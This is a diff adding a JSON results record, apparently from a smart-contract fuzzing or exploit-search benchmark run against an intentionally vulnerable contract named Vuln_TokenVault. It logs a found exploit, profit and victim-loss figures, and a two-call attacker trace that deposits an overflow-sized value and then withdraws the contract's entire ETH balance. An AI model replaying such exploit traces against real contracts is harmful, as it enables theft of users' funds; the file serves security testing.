@@ -1,0 +1,24 @@
+{
+ "file": "unchecked/Vuln_TokenVault.sol",
+ "seed": 1,
+ "budget": 3000,
+ "found": true,
+ "oracle": "O1+O2",
+ "profit_usd": 1000.0,
+ "victim_loss_usd": 10000.0,
+ "sequences": 30,
+ "txs": 78,
+ "seconds": 0.251,
+ "corpus": 9,
+ "coverage": 21,
+ "o1_time_hits": 0,
+ "trace": [
+  "attacker: target.deposit(340282366920938463463374607431768211456)",
+  "attacker: target.withdraw(balance(ETH, self))"
+ ],
+ "functions": [
+  "deposit",
+  "withdraw"
+ ],
+ "o1_time_example": []
+}
